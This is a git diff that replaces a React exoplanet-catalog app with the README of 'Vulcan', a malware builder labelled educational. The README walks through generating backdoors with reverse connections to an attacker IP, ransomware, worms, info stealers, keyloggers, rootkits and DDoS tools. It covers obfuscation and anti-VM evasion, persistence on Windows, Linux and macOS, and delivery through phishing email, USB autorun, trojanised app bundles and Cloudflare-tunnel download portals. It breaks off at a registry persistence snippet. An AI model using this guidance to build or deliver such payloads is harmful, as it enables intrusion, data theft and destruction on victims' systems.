@@ -1,278 +1,724 @@
-Welcome to the Vulcan wiki!
-import React, { useState, useMemo } from 'react';
-import { Search, Globe, BarChart3, Brain, Menu, X, Database, AlertTriangle, CheckCircle, Target, Gauge, Sparkles, Info, Eye, Star } from 'lucide-react';
-import { PieChart, Pie, Cell, AreaChart, Area, BarChart, Bar, XAxis, YAxis, CartesianGrid, Tooltip, ResponsiveContainer } from 'recharts';
+# Vulcan - Advanced Educational Framework
 
-const ExoplanetFinder = () => {
-  const [searchTerm, setSearchTerm] = useState('');
-  const [selectedPlanet, setSelectedPlanet] = useState(null);
-  const [filterType, setFilterType] = useState('all');
-  const [sortBy, setSortBy] = useState('habitability');
-  const [currentPage, setCurrentPage] = useState(1);
-  const [activeTab, setActiveTab] = useState('catalog');
-  const [sidebarOpen, setSidebarOpen] = useState(true);
-  const itemsPerPage = 12;
+![Version](https://img.shields.io/badge/version-7.9-blue.svg)
+![License](https://img.shields.io/badge/license-Educational-orange.svg)
+![Platform](https://img.shields.io/badge/platform-Linux%20%7C%20macOS%20%7C%20Windows-lightgrey.svg)
 
-  const seededRandom = (seed) => {
-    let s = seed;
-    return () => {
-      s = (s * 9301 + 49297) % 233280;
-      return s / 233280;
-    };
-  };
+> **⚠️ EDUCATIONAL USE ONLY** - This tool is designed for cybersecurity education, penetration testing training, and authorized security research. Unauthorized use is illegal and unethical.
 
-  const exoplanetData = useMemo(() => {
-    const planets = [];
-    const random = seededRandom(42);
-    const names = ['Kepler-442b', 'HD 40307g', 'Gliese 667Cc', 'TRAPPIST-1e', 'Proxima Centauri b', 'LHS 1140b', 'TOI-715b', 'K2-18b', 'Kepler-186f', 'Kepler-452b', 'TOI-700d', 'Wolf 1069b', 'GJ 1002b'];
-    const methods = ['Transit Photometry', 'Radial Velocity', 'Direct Imaging', 'Microlensing'];
-    const types = ['Super Earth', 'Mini-Neptune', 'Gas Giant', 'Terrestrial', 'Hot Jupiter', 'Ice Giant'];
-    const stellarTypes = ['M-dwarf', 'K-dwarf', 'G-dwarf', 'F-dwarf'];
-    const atmospheres = ['H2/He', 'H2O-rich', 'CO2-dominated', 'CH4-rich', 'N2/O2', 'SO2-rich', 'Unknown'];
-    
-    for (let i = 0; i < 8000; i++) {
-      const name = i < names.length ? names[i] : `${names[i % names.length]}-${Math.floor(i / names.length) + 1}`;
-      const massBase = random();
-      const mass = (massBase < 0.3 ? random() * 2 + 0.1 : massBase < 0.6 ? random() * 15 + 2 : random() * 300 + 15).toFixed(2);
-      const radius = (parseFloat(mass) < 2 ? random() * 1.5 + 0.3 : parseFloat(mass) < 17 ? random() * 3 + 1.5 : random() * 12 + 3).toFixed(2);
-      const orbitalPeriod = (random() < 0.4 ? random() * 10 + 0.5 : random() < 0.7 ? random() * 365 + 10 : random() * 4000 + 365).toFixed(1);
-      const distance = (random() < 0.2 ? random() * 25 + 4 : random() < 0.5 ? random() * 100 + 25 : random() * 500 + 100).toFixed(0);
-      const stellarType = stellarTypes[Math.floor(random() * stellarTypes.length)];
-      const stellarTemp = stellarType === 'M-dwarf' ? 3500 : stellarType === 'K-dwarf' ? 4500 : 5500;
-      const temperature = Math.floor(stellarTemp * Math.pow(parseFloat(orbitalPeriod) / 365, -0.5) * (random() * 0.4 + 0.8));
-      const atmosphere = atmospheres[Math.floor(random() * atmospheres.length)];
-      const magneticField = random() > 0.6 ? (random() * 10).toFixed(2) + ' G' : 'Not detected';
-      const tempScore = temperature > 273 && temperature < 373 ? 1.0 : Math.exp(-Math.abs(temperature - 310) / 100);
-      const massScore = parseFloat(mass) > 0.5 && parseFloat(mass) < 5 ? 1.0 : Math.exp(-Math.abs(parseFloat(mass) - 1) / 2);
-      const habitabilityScore = (tempScore * massScore * (random() * 0.4 + 0.6)).toFixed(3);
+---
 
-      planets.push({
-        id: i + 1, name, host_star: name.split('-')[0], stellar_type: stellarType, discovery_year: 1995 + Math.floor(random() * 29),
-        discovery_method: methods[Math.floor(random() * methods.length)], planet_type: types[Math.floor(random() * types.length)],
-        mass, radius, orbital_period: orbitalPeriod, distance, temperature, habitability_score: habitabilityScore, atmosphere,
-        magnetic_field: magneticField, orbital_eccentricity: random().toFixed(3),
-        water_presence: parseFloat(habitabilityScore) > 0.5 && atmosphere.includes('H2O') ? 'Likely' : 'Unknown',
-        research_priority: parseFloat(habitabilityScore) > 0.8 ? 'Critical' : parseFloat(habitabilityScore) > 0.6 ? 'High' : 'Medium'
-      });
-    }
-    return planets;
-  }, []);
+## 📋 Table of Contents
 
-  const calculateAdvancedHabitability = (planet) => {
-    const temp = planet.temperature, mass = parseFloat(planet.mass), distance = parseFloat(planet.distance);
-    const atmosphere = planet.atmosphere, orbitalPeriod = parseFloat(planet.orbital_period);
-    const eccentricity = parseFloat(planet.orbital_eccentricity);
-    
-    const tempScore = temp >= 273 && temp <= 373 ? 1.0 : temp >= 250 && temp < 273 ? 0.7 : 0.3;
-    const massScore = mass >= 0.5 && mass <= 2.0 ? 1.0 - Math.abs(mass - 1.0) * 0.3 : 0.4;
-    const atmosphereScore = atmosphere === 'N2/O2' ? 1.0 : atmosphere === 'H2O-rich' ? 0.85 : atmosphere === 'CH4-rich' ? 0.5 : 0.3;
-    const distanceScore = distance < 50 ? 1.0 : distance < 100 ? 0.85 : 0.5;
-    const tidalScore = orbitalPeriod < 10 ? 0.3 : 0.9;
-    const eccentricityScore = 1.0 - Math.min(eccentricity * 1.5, 0.7);
-    const magneticBonus = planet.magnetic_field !== 'Not detected' ? 0.1 : 0;
-    const compositeScore = tempScore * 0.35 + massScore * 0.25 + atmosphereScore * 0.20 + distanceScore * 0.10 + tidalScore * 0.05 + eccentricityScore * 0.05 + magneticBonus;
-    
-    return {
-      overall: Math.min(1.0, compositeScore),
-      breakdown: { temperature: tempScore, mass: massScore, atmosphere: atmosphereScore, distance: distanceScore, tidalLocking: tidalScore, eccentricity: eccentricityScore },
-      biosignaturePresent: atmosphere === 'N2/O2' || atmosphere === 'CH4-rich',
-      factors: {
-        liquidWater: temp >= 273 && temp <= 373, earthlikeMass: mass >= 0.5 && mass <= 2.0, stableOrbit: eccentricity < 0.3,
-        protectiveMagnetosphere: planet.magnetic_field !== 'Not detected', atmospherePresent: atmosphere !== 'Unknown', observableDistance: distance < 200
-      }
-    };
-  };
+- [Overview](#overview)
+- [Features](#features)
+- [Installation](#installation)
+- [Quick Start](#quick-start)
+- [Usage Guide](#usage-guide)
+- [Advanced Configuration](#advanced-configuration)
+- [Payload Types](#payload-types)
+- [Delivery Methods](#delivery-methods)
+- [Technical Details](#technical-details)
+- [Educational Purpose](#educational-purpose)
+- [Legal Disclaimer](#legal-disclaimer)
 
-  const aiAnalysis = useMemo(() => {
-    if (!selectedPlanet) return null;
-    const advancedHab = calculateAdvancedHabitability(selectedPlanet);
-    const habitability = advancedHab.overall, temperature = selectedPlanet.temperature;
-    let recommendation, reasoning, nextSteps, scientificValue;
-    
-    if (habitability > 0.75 && advancedHab.biosignaturePresent) {
-      recommendation = 'CRITICAL - Biosignature Target'; reasoning = `${(habitability * 100).toFixed(1)}% habitability with biosignature gases detected at ${temperature}K.`; nextSteps = ['JWST emergency time', 'Multi-telescope campaign', 'O2/CH4 analysis']; scientificValue = 10;
-    } else if (habitability > 0.7) {
-      recommendation = 'Immediate Priority'; reasoning = `${(habitability * 100).toFixed(1)}% habitability in liquid water range.`; nextSteps = ['JWST allocation', 'Atmospheric study']; scientificValue = 9;
-    } else if (habitability > 0.6) {
-      recommendation = 'High Priority'; reasoning = `${(habitability * 100).toFixed(1)}% habitability.`; nextSteps = ['Spectroscopy', 'Follow-up']; scientificValue = 7;
-    } else {
-      recommendation = 'Research Target'; reasoning = `${(habitability * 100).toFixed(1)}% habitability.`; nextSteps = ['Monitoring']; scientificValue = 5;
-    }
-    
-    return { recommendation, reasoning, nextSteps, scientificValue, habitabilityScore: habitability, advancedMetrics: advancedHab };
-  }, [selectedPlanet]);
+---
 
-  const filteredPlanets = useMemo(() => {
-    let filtered = exoplanetData.filter(p => p.name.toLowerCase().includes(searchTerm.toLowerCase()) && (filterType === 'all' || p.planet_type.toLowerCase().includes(filterType.toLowerCase())));
-    filtered.sort((a, b) => sortBy === 'habitability' ? parseFloat(b.habitability_score) - parseFloat(a.habitability_score) : parseFloat(a.distance) - parseFloat(b.distance));
-    return filtered;
-  }, [exoplanetData, searchTerm, filterType, sortBy]);
+## 🎯 Overview
 
-  const discoveryMethodStats = useMemo(() => {
-    const methods = {};
-    exoplanetData.forEach(p => methods[p.discovery_method] = (methods[p.discovery_method] || 0) + 1);
-    return Object.entries(methods).map(([name, value]) => ({ name, value }));
-  }, [exoplanetData]);
+**Vulcan** (FIRE Framework) is an advanced educational tool designed to demonstrate malware generation techniques, persistence mechanisms, and delivery methods for cybersecurity professionals and researchers. It provides a comprehensive platform for understanding how malicious software operates across different operating systems.
 
-  const planetTypeStats = useMemo(() => {
-    const types = {};
-    exoplanetData.forEach(p => types[p.planet_type] = (types[p.planet_type] || 0) + 1);
-    return Object.entries(types).map(([name, value]) => ({ name, value }));
-  }, [exoplanetData]);
+### Key Capabilities
 
-  const COLORS = ['#8b5cf6', '#06b6d4', '#10b981', '#f59e0b', '#ef4444', '#ec4899'];
-  const paginatedPlanets = filteredPlanets.slice((currentPage - 1) * itemsPerPage, currentPage * itemsPerPage);
-  const totalPages = Math.ceil(filteredPlanets.length / itemsPerPage);
+- **Cross-platform payload generation** (Windows, Linux, macOS, Multi-OS)
+- **9 different payload types** for educational analysis
+- **Advanced evasion techniques** (obfuscation, anti-debug, anti-VM)
+- **Multiple persistence mechanisms** (registry, cron, systemd, LaunchAgent, etc.)
+- **7 delivery methods** including Cloudflare tunnels
+- **Fake GUI social engineering** demonstrations
+- **Automatic execution** and persistence setup
 
-  return (
-    <div className="min-h-screen bg-gradient-to-br from-slate-900 via-purple-900 to-slate-900">
-      <div className="bg-black/30 backdrop-blur-xl border-b border-white/20 sticky top-0 z-50">
-        <div className="container mx-auto px-6 py-4 flex items-center justify-between">
-          <div className="flex items-center gap-4">
-            <button onClick={() => setSidebarOpen(!sidebarOpen)} className="p-2 rounded-lg bg-white/10">{sidebarOpen ? <X className="w-5 h-5 text-white" /> : <Menu className="w-5 h-5 text-white" />}</button>
-            <Brain className="w-10 h-10 text-purple-400" />
-            <div><h1 className="text-2xl font-bold text-white">AI Exoplanet Observatory</h1><p className="text-sm text-gray-300">Deep Space Intelligence Network</p></div>
-          </div>
-          <div className="text-white bg-white/10 px-4 py-2 rounded-xl"><span className="font-bold text-purple-300">{exoplanetData.length.toLocaleString()}</span> Exoplanets</div>
-        </div>
-      </div>
+---
 
-      <div className="flex">
-        {sidebarOpen && (
-          <div className="w-80 bg-black/30 backdrop-blur-xl border-r border-white/20 min-h-screen p-6">
-            <div className="relative mb-6"><Search className="absolute left-4 top-4 w-5 h-5 text-gray-400" /><input type="text" placeholder="Search..." value={searchTerm} onChange={(e) => setSearchTerm(e.target.value)} className="w-full pl-12 pr-4 py-4 bg-white/10 border border-white/30 rounded-xl text-white focus:ring-2 focus:ring-purple-500" /></div>
-            <div className="space-y-4 mb-6">
-              <select value={filterType} onChange={(e) => setFilterType(e.target.value)} className="w-full px-4 py-3 bg-white/10 border border-white/20 rounded-xl text-white"><option value="all">All Types</option><option value="terrestrial">Terrestrial</option><option value="super earth">Super Earths</option></select>
-              <select value={sortBy} onChange={(e) => setSortBy(e.target.value)} className="w-full px-4 py-3 bg-white/10 border border-white/20 rounded-xl text-white"><option value="habitability">Habitability</option><option value="distance">Distance</option></select>
-            </div>
-            <div className="bg-white/10 rounded-xl p-5 border border-white/20">
-              <h3 className="text-white font-bold mb-4 flex items-center gap-2"><Database className="w-5 h-5 text-purple-400" />Statistics</h3>
-              <div className="space-y-3 text-sm">
-                <div className="flex justify-between p-2 rounded bg-white/5"><span className="text-gray-300">Results</span><span className="text-white font-bold">{filteredPlanets.length.toLocaleString()}</span></div>
-                <div className="flex justify-between p-2 rounded bg-green-500/10"><span className="text-green-300">High Priority</span><span className="text-green-400 font-bold">{filteredPlanets.filter(p => parseFloat(p.habitability_score) > 0.7).length}</span></div>
-              </div>
-            </div>
-          </div>
-        )}
+## ✨ Features
 
-        <div className="flex-1">
-          <div className="bg-black/20 border-b border-white/20 px-6 flex gap-1">
-            {[{ id: 'catalog', label: 'Catalog', icon: Globe }, { id: 'analytics', label: 'Analytics', icon: BarChart3 }].map(tab => {
-              const Icon = tab.icon;
-              return <button key={tab.id} onClick={() => setActiveTab(tab.id)} className={`flex items-center gap-2 px-6 py-4 font-semibold ${activeTab === tab.id ? 'border-b-2 border-purple-500 text-purple-300' : 'text-gray-300'}`}><Icon className="w-4 h-4" />{tab.label}</button>;
-            })}
-          </div>
+### Core Features
 
-          {activeTab === 'catalog' && (
-            <div className="p-6 space-y-8">
-              <h2 className="text-3xl font-bold text-white flex items-center gap-3"><Globe className="w-8 h-8 text-purple-400" />Exoplanet Catalog - {filteredPlanets.length.toLocaleString()} Results</h2>
+| Feature | Description |
+|---------|-------------|
+| **Multi-OS Support** | Generate payloads for Windows, Linux, macOS, or auto-detecting Multi-OS variants |
+| **Auto-Execution** | Automatic installation and execution with configurable persistence |
+| **Fake GUI** | Social engineering demonstrations with fake "System Update" windows |
+| **Encryption** | 5 encryption algorithms (AES-256-GCM, ChaCha20, Blowfish, Serpent, Twofish) |
+| **Obfuscation** | 5 levels from basic to military-grade |
+| **Anti-Analysis** | Anti-debugging and anti-VM detection techniques |
+| **Cloudflare Tunnels** | Secure HTTPS delivery via Cloudflare infrastructure |
 
-              {selectedPlanet && aiAnalysis && (
-                <div className="bg-white/5 rounded-2xl border border-white/10 p-8">
-                  <div className="flex justify-between mb-6">
-                    <div><h3 className="text-3xl font-bold text-white">{selectedPlanet.name}</h3><p className="text-xl text-gray-300">{selectedPlanet.host_star} ({selectedPlanet.stellar_type})</p></div>
-                    <button onClick={() => setSelectedPlanet(null)} className="p-2 hover:bg-white/10 rounded-lg"><X className="w-6 h-6 text-gray-400" /></button>
-                  </div>
+### Platform-Specific Features
 
-                  <div className="grid grid-cols-4 gap-4 mb-6">
-                    {[['Distance', selectedPlanet.distance + ' ly'], ['Temp', selectedPlanet.temperature + ' K'], ['Mass', selectedPlanet.mass + ' M⊕'], ['Radius', selectedPlanet.radius + ' R⊕']].map(([l, v]) => <div key={l} className="p-4 rounded-xl bg-white/5"><span className="text-gray-400 text-sm">{l}</span><div className="text-2xl font-bold text-white">{v}</div></div>)}
-                  </div>
+#### Windows
+- Registry persistence (HKCU Run keys)
+- Startup folder deployment
+- WMI event subscriptions
+- Scheduled tasks
 
-                  <div className="bg-white/10 rounded-xl p-6 border border-white/20">
-                    <div className="flex items-center gap-3 mb-4"><Brain className="w-6 h-6 text-purple-400" /><h3 className="text-white font-bold text-lg flex-1">{aiAnalysis.recommendation}</h3><div className="text-3xl font-bold text-yellow-400">{aiAnalysis.scientificValue}/10</div></div>
+#### Linux
+- Cron jobs
+- Systemd services
+- Init.d scripts
+- Profile modifications
 
-                    <div className="p-4 rounded-lg bg-purple-500/10 border border-purple-500/30 mb-4">
-                      <h4 className="text-purple-200 font-bold mb-3 flex items-center gap-2"><Gauge className="w-5 h-5" />Habitability: {(aiAnalysis.habitabilityScore * 100).toFixed(1)}%</h4>
-                      <div className="grid grid-cols-3 gap-3 mb-3">
-                        {Object.entries(aiAnalysis.advancedMetrics.breakdown).map(([f, s]) => <div key={f} className="text-center p-2 rounded bg-white/10"><div className="text-xs text-gray-300 capitalize">{f}</div><div className="text-lg font-bold" style={{color: s > 0.7 ? '#4ade80' : s > 0.4 ? '#facc15' : '#f87171'}}>{(s * 100).toFixed(0)}%</div></div>)}
-                      </div>
-                      <div className="w-full bg-gray-700 rounded-full h-3"><div className={`h-3 rounded-full ${aiAnalysis.habitabilityScore > 0.7 ? 'bg-green-500' : aiAnalysis.habitabilityScore > 0.5 ? 'bg-yellow-500' : 'bg-red-500'}`} style={{width: `${aiAnalysis.habitabilityScore * 100}%`}} /></div>
-                    </div>
+#### macOS
+- LaunchAgents
+- LaunchDaemons
+- Login items
+- Cron jobs
 
-                    <div className="grid grid-cols-3 gap-2 mb-4">
-                      {Object.entries(aiAnalysis.advancedMetrics.factors).map(([f, p]) => <div key={f} className={`p-2 rounded text-xs flex items-center gap-2 ${p ? 'bg-green-500/10 border border-green-500/30' : 'bg-red-500/10 border border-red-500/30'}`}>{p ? <CheckCircle className="w-3 h-3 text-green-400" /> : <X className="w-3 h-3 text-red-400" />}<span className={p ? 'text-green-200' : 'text-red-200'}>{f.replace(/([A-Z])/g, ' $1')}</span></div>)}
-                    </div>
+---
 
-                    <div className="p-4 rounded bg-white/5 mb-4"><h4 className="text-purple-300 font-semibold mb-2"><Info className="w-4 h-4 inline mr-2" />Analysis</h4><p className="text-gray-200 text-sm">{aiAnalysis.reasoning}</p></div>
+## 📦 Installation
 
-                    {aiAnalysis.advancedMetrics.biosignaturePresent && <div className="p-4 rounded bg-yellow-500/20 border-2 border-yellow-500/50 animate-pulse mb-4"><Sparkles className="w-5 h-5 text-yellow-400 inline mr-2" /><span className="text-yellow-300 font-bold">POTENTIAL BIOSIGNATURE DETECTED</span></div>}
+### Prerequisites
 
-                    <div className="p-4 rounded bg-blue-500/10 border border-blue-500/20"><h4 className="text-blue-300 font-semibold mb-3"><Target className="w-4 h-4 inline mr-2" />Action Plan</h4>{aiAnalysis.nextSteps.map((s, i) => <div key={i} className="text-gray-200 text-sm mb-1">{i + 1}. {s}</div>)}</div>
-                  </div>
-                </div>
-              )}
+```bash
+# Required
+python3 >= 3.7
+pip/pip3
+git (optional)
 
-              <div className="grid grid-cols-1 md:grid-cols-2 lg:grid-cols-3 gap-6">
-                {paginatedPlanets.map(p => (
-                  <div key={p.id} onClick={() => setSelectedPlanet(p)} className="bg-white/5 rounded-2xl border border-white/10 p-6 cursor-pointer hover:bg-white/10 transition-all">
-                    <div className="flex justify-between mb-4">
-                      <div className={`px-3 py-1 rounded-full text-xs font-bold ${p.planet_type === 'Terrestrial' ? 'bg-green-500/20 text-green-300' : 'bg-blue-500/20 text-blue-300'}`}>{p.planet_type}</div>
-                      <div className={`px-2 py-1 rounded text-xs ${p.research_priority === 'Critical' ? 'bg-red-500/20 text-red-300' : 'bg-yellow-500/20 text-yellow-300'}`}>{p.research_priority}</div>
-                    </div>
-                    <h3 className="text-xl font-bold text-white mb-2">{p.name}</h3>
-                    <p className="text-gray-300 mb-4">{p.host_star}</p>
-                    <div className="space-y-2 text-sm">
-                      <div className="flex justify-between"><span className="text-gray-400">Distance:</span><span className="text-white">{p.distance} ly</span></div>
-                      <div className="flex justify-between"><span className="text-gray-400">Temp:</span><span className="text-white">{p.temperature} K</span></div>
-                      <div className="flex justify-between"><span className="text-gray-400">Habitability:</span><span className={`font-bold ${parseFloat(p.habitability_score) > 0.7 ? 'text-green-400' : 'text-yellow-400'}`}>{p.habitability_score}</span></div>
-                    </div>
-                  </div>
-                ))}
-              </div>
+# Optional (recommended)
+upx          # Executable compression
+sendmail     # Email delivery
+wget/curl    # Cloudflare tunnel downloads
+```
 
-              {totalPages > 1 && (
-                <div className="flex items-center justify-center gap-2">
-                  <button onClick={() => setCurrentPage(p => Math.max(1, p - 1))} className="px-4 py-2 bg-white/10 rounded text-white">←</button>
-                  <span className="text-white">Page {currentPage} of {totalPages}</span>
-                  <button onClick={() => setCurrentPage(p => Math.min(totalPages, p + 1))} className="px-4 py-2 bg-white/10 rounded text-white">→</button>
-                </div>
-              )}
-            </div>
-          )}
+### System Requirements
 
-          {activeTab === 'analytics' && (
-            <div className="p-6 space-y-8">
-              <h2 className="text-3xl font-bold text-white">Analytics Dashboard</h2>
-              <div className="grid grid-cols-2 gap-6">
-                <div className="bg-white/5 rounded-2xl p-6">
-                  <h3 className="text-xl font-bold text-white mb-4">Discovery Methods</h3>
-                  <ResponsiveContainer width="100%" height={300}>
-                    <PieChart>
-                      <Pie data={discoveryMethodStats} cx="50%" cy="50%" outerRadius={100} dataKey="value" label>
-                        {discoveryMethodStats.map((e, i) => <Cell key={i} fill={COLORS[i % COLORS.length]} />)}
-                      </Pie>
-                      <Tooltip />
-                    </PieChart>
-                  </ResponsiveContainer>
-                </div>
-                <div className="bg-white/5 rounded-2xl p-6">
-                  <h3 className="text-xl font-bold text-white mb-4">Planet Types</h3>
-                  <ResponsiveContainer width="100%" height={300}>
-                    <BarChart data={planetTypeStats}>
-                      <CartesianGrid strokeDasharray="3 3" stroke="#ffffff20" />
-                      <XAxis dataKey="name" stroke="#fff" fontSize={11} />
-                      <YAxis stroke="#fff" />
-                      <Tooltip />
-                      <Bar dataKey="value" fill="#8b5cf6" />
-                    </BarChart>
-                  </ResponsiveContainer>
-                </div>
-              </div>
-              <div className="grid grid-cols-4 gap-4">
-                {[['Total Planets', exoplanetData.length, Globe], ['High Priority', filteredPlanets.filter(p => parseFloat(p.habitability_score) > 0.7).length, Star], ['With Atmosphere', filteredPlanets.filter(p => p.atmosphere !== 'Unknown').length, Eye], ['Within 100 ly', filteredPlanets.filter(p => parseFloat(p.distance) < 100).length, Target]].map(([label, value, Icon]) => (
-                  <div key={label} className="bg-gradient-to-br from-purple-500/20 to-blue-500/10 rounded-xl p-6 text-center">
-                    <Icon className="w-8 h-8 text-purple-400 mx-auto mb-3" />
-                    <div className="text-3xl font-bold text-purple-300">{value.toLocaleString()}</div>
-                    <div className="text-sm text-gray-300 mt-2">{label}</div>
-                  </div>
-                ))}
-              </div>
-            </div>
-          )}
-        </div>
-      </div>
-    </div>
-  );
-};
+- **OS**: Linux, macOS, or Windows (WSL/MSYS)
+- **RAM**: 2GB minimum
+- **Disk**: 500MB free space
+- **Network**: Internet connection (for dependencies)
 
-export default ExoplanetFinder;
+### Installation Steps
+
+```bash
+# Clone the repository
+git clone https://github.com/Akshithsurya/Vulcan.git
+cd Vulcan
+
+# Make the script executable
+chmod +x vulcan.sh
+
+# Run the tool
+./vulcan.sh
+```
+
+The script will automatically:
+1. Check for required dependencies
+2. Create a Python virtual environment
+3. Install necessary packages (PyInstaller, cryptography, Flask, etc.)
+4. Set up the build environment
+
+---
+
+## 🚀 Quick Start
+
+### Basic Usage
+
+```bash
+# Run Vulcan
+./vulcan.sh
+
+# Follow the interactive prompts:
+# 1. Enter attacker IP (default: 127.0.0.1)
+# 2. Enter attacker port (default: 4444)
+# 3. Select target OS (Windows/Linux/macOS/Multi-OS)
+# 4. Choose payload type (1-9)
+# 5. Configure auto-execution and fake GUI
+# 6. Select delivery method (optional)
+```
+
+### Example: Creating a Multi-OS Backdoor
+
+```bash
+./vulcan.sh
+
+# Configuration prompts:
+Attacker IP: 192.168.1.100
+Attacker Port: 4444
+Target OS: 4 (Multi-OS)
+Payload Type: 2 (Backdoor)
+Auto-Execution: Y
+Fake GUI: Y
+Persistence: 2 (Startup Folder for Windows)
+Delivery Method: 8 (Skip)
+```
+
+**Output**: A multi-OS executable that auto-detects the target platform and executes accordingly.
+
+---
+
+## 📖 Usage Guide
+
+### Interactive Configuration
+
+#### 1. Network Configuration
+
+```
+Enter attacker IP address [default: 127.0.0.1]: 
+Enter attacker port [default: 4444]: 
+```
+
+**IP Validation**:
+- Validates IPv4 format
+- Warns for private IP ranges (10.x, 172.16-31.x, 192.168.x)
+- Rejects invalid addresses (0.0.0.0, 255.255.255.255)
+
+**Port Validation**:
+- Range: 1-65535
+- Warns for reserved ports (22, 80, 443, etc.)
+
+#### 2. Target Operating System
+
+```
+SELECT TARGET OPERATING SYSTEM:
+1) Windows
+2) Linux
+3) macOS
+4) Multi-OS (auto-detect target OS and execute appropriate payload)
+```
+
+**Multi-OS Mode**: Creates a single executable that automatically detects the target OS and executes platform-specific code.
+
+#### 3. Payload Type Selection
+
+See [Payload Types](#payload-types) for detailed descriptions.
+
+#### 4. Auto-Execution Configuration
+
+```
+Enable auto-execution on installation? [Y/n]: Y
+```
+
+When enabled, payload will:
+- Automatically execute on system startup
+- Install persistence mechanisms
+- Hide from casual observation
+
+**Persistence Methods**:
+- **Windows**: Registry, Startup Folder, WMI, Scheduled Tasks
+- **Linux**: Cron, Systemd, Init.d, Profile
+- **macOS**: LaunchAgent, LaunchDaemon, Login Items
+
+#### 5. Fake GUI Configuration
+
+```
+Enable Fake GUI (Social Engineering)? [Y/n]: Y
+```
+
+Shows a fake "System Update" window while the payload executes in the background.
+
+### Advanced Configuration
+
+```
+Configure advanced options? [y/N]: y
+```
+
+**Advanced Options Include**:
+- Encryption algorithm selection
+- Obfuscation level (1-5)
+- Packing method (UPX, MPRESS, Custom)
+- Anti-debugging techniques
+- Anti-VM detection
+- Shellcode injection
+- Process hollowing
+- Runtime decryption
+
+---
+
+## 🎯 Payload Types
+
+### 1. Bricker (System Destroyer)
+**Educational Purpose**: Demonstrates destructive capabilities
+- **Behavior**: Simulates system-level damage
+- **Techniques**: File system manipulation, boot record modification
+- **Use Case**: Understanding ransomware attack vectors
+
+### 2. Backdoor (Remote Access)
+**Educational Purpose**: Remote access trojan (RAT) demonstration
+- **Behavior**: Establishes reverse connection to attacker
+- **Techniques**: Socket programming, command execution
+- **Use Case**: Penetration testing and red team exercises
+
+### 3. Ransomware (File Encryptor)
+**Educational Purpose**: Encryption-based attacks
+- **Behavior**: File encryption with Fernet (symmetric encryption)
+- **Techniques**: Cryptography, file traversal, ransom notes
+- **Use Case**: Ransomware defense training
+
+### 4. Worm (Network Spreader)
+**Educational Purpose**: Network propagation techniques
+- **Behavior**: Network scanning and self-replication
+- **Techniques**: Port scanning, exploit delivery, lateral movement
+- **Use Case**: Network security testing
+
+### 5. Info Stealer (Data Exfiltration)
+**Educational Purpose**: Data theft mechanisms
+- **Behavior**: Collects system information, credentials, files
+- **Techniques**: Registry access, browser data extraction, keylogging
+- **Use Case**: Data loss prevention (DLP) testing
+
+### 6. Network Destroyer (DDoS Tool)
+**Educational Purpose**: Denial-of-service demonstrations
+- **Behavior**: Network traffic generation
+- **Techniques**: Packet flooding, amplification attacks
+- **Use Case**: Network resilience testing
+
+### 7. Keylogger (Input Capture)
+**Educational Purpose**: Keystroke monitoring
+- **Behavior**: Records keyboard input
+- **Techniques**: Input hooking, clipboard monitoring
+- **Use Case**: Endpoint detection and response (EDR) testing
+
+### 8. Rootkit (System Stealth)
+**Educational Purpose**: Stealth and evasion techniques
+- **Behavior**: Hides processes, files, network connections
+- **Techniques**: API hooking, kernel-mode operations
+- **Use Case**: Advanced persistent threat (APT) simulation
+
+### 9. Custom Payload Template
+**Educational Purpose**: Custom malware development
+- **Behavior**: User-defined functionality
+- **Techniques**: Modular design, extensible framework
+- **Use Case**: Tailored security testing scenarios
+
+---
+
+## 📡 Delivery Methods
+
+### 1. Email Delivery
+Generates phishing email templates with attachments.
+
+**Features**:
+- HTML email templates
+- Convincing social engineering messages
+- Attachment handling
+- Multiple recipient support
+
+**Configuration**:
+```bash
+Delivery Method: 1 (Email)
+Enter recipient email: target@example.com
+```
+
+### 2. USB Drive Preparation
+Prepares USB autorun payloads.
+
+**Features**:
+- Autorun.inf generation
+- Icon spoofing
+- Hidden file attributes
+
+### 3. Web Server Hosting
+Sets up HTTP server for payload delivery.
+
+**Features**:
+- Flask-based web server
+- Download portal with fake UI
+- Access logging
+
+### 4. Network Distribution
+Deploys across network shares.
+
+**Features**:
+- SMB/CIFS deployment
+- Network scanning
+- Batch deployment
+
+### 5. Social Engineering Kit
+Creates convincing delivery mechanisms.
+
+**Features**:
+- Document bundling
+- Icon spoofing
+- Fake installers
+
+### 6. Application Bundling
+Bundles payload with legitimate software.
+
+**Features**:
+- Binary merging
+- Execution chaining
+- Legitimate app preservation
+
+### 7. Cloudflare Tunnel (HTTPS)
+**Most Secure Delivery Method**
+
+Creates an HTTPS download portal via Cloudflare's infrastructure.
+
+**Features**:
+- Automatic HTTPS encryption
+- No port forwarding required
+- Professional download portal
+- QR code generation (if qrencode available)
+- Access logging
+
+**Usage**:
+```bash
+Delivery Method: 7 (Cloudflare Tunnel)
+Enter local port [default: 8080]: 8080
+```
+
+**Generates**:
+- Secure HTTPS URL: `https://xxxxx.trycloudflare.com`
+- Direct download link: `https://xxxxx.trycloudflare.com/download`
+- Tunnel information file with management commands
+
+**Stopping the Tunnel**:
+```bash
+# Commands provided in tunnel_info.txt
+kill <server_pid>
+kill <tunnel_pid>
+```
+
+---
+
+## 🔧 Technical Details
+
+### Architecture
+
+```
+vulcan.sh
+├── Environment Setup
+│   ├── Dependency Checking
+│   ├── Virtual Environment Creation
+│   └── Package Installation
+├── Configuration Management
+│   ├── Interactive Prompts
+│   ├── Validation Functions
+│   └── Config File Storage
+├── Payload Generation
+│   ├── Template Selection
+│   ├── Code Generation
+│   ├── Obfuscation Application
+│   └── Anti-Analysis Techniques
+├── Compilation
+│   ├── PyInstaller Execution
+│   ├── Platform-Specific Flags
+│   └── Packing/Compression
+└── Delivery
+    ├── Method Selection
+    ├── Packaging
+    └── Distribution
+```
+
+### Build Process
+
+1. **Environment Initialization**
+   - Creates isolated Python virtual environment
+   - Installs dependencies (PyInstaller, cryptography, Flask, etc.)
+   - Sets up temporary build directories
+
+2. **Payload Template Generation**
+   - Selects appropriate template based on payload type
+   - Injects configuration (IP, port, persistence method)
+   - Adds auto-execution and fake GUI code if enabled
+
+3. **Obfuscation & Evasion**
+   - Applies selected obfuscation level
+   - Adds anti-debugging checks
+   - Implements anti-VM detection
+
+4. **Compilation**
+   - PyInstaller creates standalone executable
+   - Platform-specific compilation flags
+   - Optional UPX compression
+
+5. **Metadata Generation**
+   - Creates `.meta` file with build information
+   - SHA256 hash calculation
+   - Configuration documentation
+
+### Persistence Mechanisms
+
+#### Windows
+
+**Registry Run Key**:
+```python
+import winreg
+key = winreg.HKEY_CURRENT_USER
